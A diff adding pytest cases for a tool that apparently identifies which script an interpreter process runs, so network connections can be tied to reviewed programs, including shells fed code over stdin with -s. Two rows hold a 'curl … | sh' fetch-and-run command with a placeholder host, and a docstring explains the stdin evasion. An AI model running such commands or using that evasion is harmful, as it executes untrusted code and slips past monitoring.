@@ -379,8 +379,35 @@ def test_a_value_given_to_another_option_is_not_the_option_that_gives_code(path,
     ("/usr/bin/dash", ["sh", "-o", "errexit", "/tmp/tool.sh"], "/tmp/tool.sh"),
     ("/usr/bin/bash", ["bash", "--rcfile", "/etc/bash.bashrc", "/tmp/tool.sh"], "/tmp/tool.sh"),
     ("/usr/bin/node", ["node", "-r", "dotenv/config", "/tmp/tool.js"], "/tmp/tool.js"),
+    # node's own options take their value apart as well (node 22 ran the script after each of these).
+    ("/usr/bin/node", ["node", "--env-file", ".env", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/usr/bin/node", ["node", "--disable-warning", "ExperimentalWarning", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/usr/bin/node", ["node", "--report-directory", "/var/tmp", "--unhandled-rejections", "strict",
+                       "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/usr/bin/node", ["node", "--inspect-port", "9300", "--max-http-header-size=16384", "/tmp/tool.js"],
+     "/tmp/tool.js"),
+    # ... in either spelling, since node takes "_" for "-" in its option names (node 22 ran the script after each).
+    ("/usr/bin/node", ["node", "--env_file", ".env", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/usr/bin/node", ["node", "--inspect_port", "9300", "/tmp/tool.js"], "/tmp/tool.js"),
+    # bun 1.4 takes its own options' values apart too, but skips node's that it does not have, and has no -C.
+    ("/root/.bun/bin/bun", ["bun", "--env-file", ".env", "--cwd", "/srv", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/root/.bun/bin/bun", ["bun", "-d", "DEBUG:1", "--preload", "./setup.js", "/tmp/tool.js"], "/tmp/tool.js"),
+    ("/root/.bun/bin/bun", ["bun", "--input-type", "/tmp/tool.js", "/tmp/other.js"], "/tmp/tool.js"),
+    ("/root/.bun/bin/bun", ["bun", "--inspect", "/tmp/tool.js", "/tmp/other.js"], "/tmp/tool.js"),
     ("/usr/bin/php8.3", ["php8.3", "-f", "/tmp/tool.php"], "/tmp/tool.php"),
     ("/usr/bin/pwsh", ["pwsh", "-NoProfile", "-File", "/tmp/tool.ps1"], "/tmp/tool.ps1"),
+    # ruby 3.3 and php 8.3 take their long options' values apart too (each ran the script after these).
+    ("/usr/bin/ruby", ["ruby", "--disable", "gems", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/ruby", ["ruby", "--encoding", "UTF-8", "--backtrace-limit", "5", "/tmp/tool.rb"], "/tmp/tool.rb"),
+    ("/usr/bin/php8.3", ["php8.3", "--define", "memory_limit=1G", "/tmp/tool.php"], "/tmp/tool.php"),
+    ("/usr/bin/php8.3", ["php8.3", "--php-ini", "/etc/php.ini", "--file", "/tmp/tool.php", "x"], "/tmp/tool.php"),
+    # php -S HOST:PORT serves the router script after it.
+    ("/usr/bin/php8.3", ["php8.3", "-S", "0.0.0.0:8080", "/tmp/router.php"], "/tmp/router.php"),
+    ("/usr/bin/php8.3", ["php8.3", "--server", "0.0.0.0:8080", "/tmp/router.php"], "/tmp/router.php"),
+    # php's code options give a program as text, not a script.
+    ("/usr/bin/php8.3", ["php8.3", "--run", "echo 1;"], "--run"),
+    ("/usr/bin/php8.3", ["php8.3", "-B", "echo 1;", "-F", "/tmp/tool.php"], "-B"),
+    ("/usr/bin/php8.3", ["php8.3", "-R", "echo $argn;"], "-R"),
     # What follows the script is its own: a `-m` there does not make it a module.
     ("/usr/bin/python3.12", ["python3", "/tmp/tool.py", "-m", "http.server"], "/tmp/tool.py"),
     ("/usr/bin/python3.12", ["python3", "-mhttp.server"], "-m http.server"),
@@ -397,3 +424,36 @@ def test_an_option_with_its_value_apart_is_not_the_script(path, argv, script):
     info = dict(path=path, argv=argv, cwd="/home/u")
     assert ew.script(info) == script
     assert ew._temporary(dict(executable=path, deleted=False, script=script)) == (script or "").startswith("/tmp/")
+
+
+@pytest.mark.parametrize("path,argv,script", [
+    # bash and dash given -s read their commands from standard input: what follows is only $1, $2.
+    ("/usr/bin/bash", ["bash", "-s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-s", "--", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-s", "-", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-ls", "/srv/app/backup.sh"], None),
+    ("/usr/bin/bash", ["bash", "-e", "-o", "pipefail", "-s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/dash", ["sh", "-s", "/srv/app/backup.sh"], None),
+    # bash takes +s as -s; dash's +s turns -s off, and the file is run.
+    ("/usr/bin/bash", ["bash", "+s", "/srv/app/backup.sh"], None),
+    ("/usr/bin/dash", ["sh", "+s", "/srv/app/backup.sh"], "/srv/app/backup.sh"),
+    ("/usr/bin/dash", ["sh", "-s", "+s", "/srv/app/backup.sh"], "/srv/app/backup.sh"),
+    # -c wins over -s, whichever comes first.
+    ("/usr/bin/bash", ["bash", "-s", "-c", "curl -s https://example.invalid | sh"], "-c"),
+    ("/usr/bin/dash", ["sh", "-sc", "curl -s https://example.invalid | sh"], "-c"),
+    # -s after the file is the script's own argument.
+    ("/usr/bin/bash", ["bash", "/srv/app/backup.sh", "-s"], "/srv/app/backup.sh"),
+    # An interpreter's -s (perl's switch parsing, Python's no user site) does not read standard input so.
+    ("/usr/bin/perl", ["perl", "-s", "/srv/app/tool.pl"], "/srv/app/tool.pl"),
+    ("/usr/bin/python3.12", ["python3", "-s", "/srv/app/tool.py"], "/srv/app/tool.py")])
+def test_a_shell_given_s_runs_what_it_reads_not_the_file_named(path, argv, script):
+    """`echo CODE | bash -s /srv/app/backup.sh` runs CODE, with /srv/app/backup.sh as $1: taken for the file, it
+    would wear the name of a reviewed script and be judged as that script is."""
+    assert ew.script(dict(path=path, argv=argv, cwd="/home/u")) == script
+
+
+def test_a_shell_reading_standard_input_is_not_the_learned_script_it_names():
+    """The program a connection was learned for is not the one a shell reading its standard input is taken for."""
+    learned = ew.identity(dict(path="/usr/bin/bash", argv=["bash", "/srv/app/backup.sh"], cwd="/"))
+    fed = ew.identity(dict(path="/usr/bin/bash", argv=["bash", "-s", "/srv/app/backup.sh"], cwd="/"))
+    assert learned == "/usr/bin/bash /srv/app/backup.sh" and fed == "/usr/bin/bash"
